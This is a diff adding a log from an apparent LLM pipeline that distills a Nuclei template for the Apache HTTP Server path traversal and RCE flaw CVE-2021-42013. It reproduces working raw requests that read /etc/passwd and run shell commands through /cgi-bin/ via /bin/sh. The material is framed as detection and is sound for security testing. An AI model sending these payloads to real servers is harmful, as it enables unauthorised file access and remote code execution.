@@ -1,0 +1,45 @@
+2026-08-07 22:26:57,252 - INFO     - Fetching content from URL using undetected-chromedriver: https://raw.githubusercontent.com/projectdiscovery/nuclei-templates/a5032b272e65250faf1161d46484fb9610fe89d9/http/cves/2021/CVE-2021-42013.yaml...
+2026-08-07 22:27:11,712 - INFO     - Found CVE ID(s): CVE-2021-42013, CVE-2021-41773
+2026-08-07 22:27:11,919 - INFO     - Requesting LLM to distill thought-template...
+2026-08-07 22:27:15,967 - INFO     - Distilled thought-template:
+### Vulnerability Class: Path Traversal and Remote Code Execution in Apache HTTP Server 2.4.49 and 2.4.50 (CVE-2021-42013, CWE-22)
+
+**Core Principle / Root Cause**: The vulnerability stems from a flawed path normalization logic introduced in Apache HTTP Server versions 2.4.49 and 2.4.50 (as an incomplete fix for CVE-2021-41773). The server fails to properly sanitize URL-encoded characters representing dot-dot-slash sequences (`..`), allowing attackers to map URLs to files and directories located outside the expected document root. When combined with misconfigurations or enabled modules like `mod_cgi`, this traversal enables arbitrary file access and remote code execution.
+
+**Attack Pattern / Methodology**:
+- **Payload Encoding**: Attackers bypass basic filters by double URL-encoding or obfuscating dot-dot-slash sequences (e.g., using `%%32%65%%32%65` or `.%%32%65`).
+- **HTTP Endpoint Targeting**: Requests are directed at web roots or alias directories (such as `/icons/` or `/cgi-bin/`) that permit mapping outside the document root if unrestricted by "require all denied" directives.
+- **Remote Code Execution (RCE) Escalation**: By combining the path traversal technique with endpoints handled by interpreter modules like `mod_cgi` (e.g., targeting `/bin/sh` via `/cgi-bin/`), attackers can pass arbitrary commands in the HTTP request body to achieve RCE.
+
+**Detection / Verification Strategy**:
+- Send malicious HTTP `GET` requests containing encoded traversal sequences (e.g., `%%32%65%%32%65`) to retrieve sensitive system files like `/etc/passwd`.
+- Verify the presence of local file inclusion (LFI) by inspecting the response for characteristic patterns (e.g., `root:.*:0:0:`).
+- Test for remote code execution by sending a `POST` request to `/cgi-bin/` with traversal sequences pointing to a shell binary, supplying a command payload in the request body, and checking for successful command output execution.
+
+**Concrete Example Analysis**:
+The provided Nuclei template demonstrates the exact exploit pattern for CVE-2021-42013 using raw HTTP requests:
+
+```yaml
+http:
+  - raw:
+      - |+
+        GET /icons/%%32%65%%32%65/%%32%65%%32%65/%%32%65%%32%65/%%32%65%%32%65/%%32%65%%32%65/%%32%65%%32%65/%%32%65%%32%65/etc/passwd HTTP/1.1
+        Host: {{Hostname}}
+        Origin: {{BaseURL}}
+
+      - |+
+        GET /icons/.%%32%65/.%%32%65/.%%32%65/.%%32%65/.%%32%65/.%%32%65/.%%32%65/etc/passwd HTTP/1.1
+        Host: {{Hostname}}
+        Origin: {{BaseURL}}
+
+      - |+
+        POST /cgi-bin/%%32%65%%32%65/%%32%65%%32%65/%%32%65%%32%65/%%32%65%%32%65/%%32%65%%32%65/%%32%65%%32%65/%%32%65%%32%65/bin/sh HTTP/1.1
+        Host: {{Hostname}}
+        Origin: {{BaseURL}}
+        Content-Type: application/x-www-form-urlencoded
+
+        echo Content-Type: text/plain; echo; {{cmd}}
+```
+
+- **First & Second Requests (LFI)**: Use URL-encoded dot sequences (`%%32%65%%32%65` or `.%%32%65`) to traverse upwards from the `/icons/` directory to the root directory and read `/etc/passwd`.
+- **Third Request (RCE)**: Targets `/cgi-bin/` combined with traversal strings to reach `/bin/sh`. The `POST` body executes an arbitrary command (`echo 31024-1202-EVC | rev`) by leveraging `mod_cgi` functionality, printing the output back in the HTTP response.
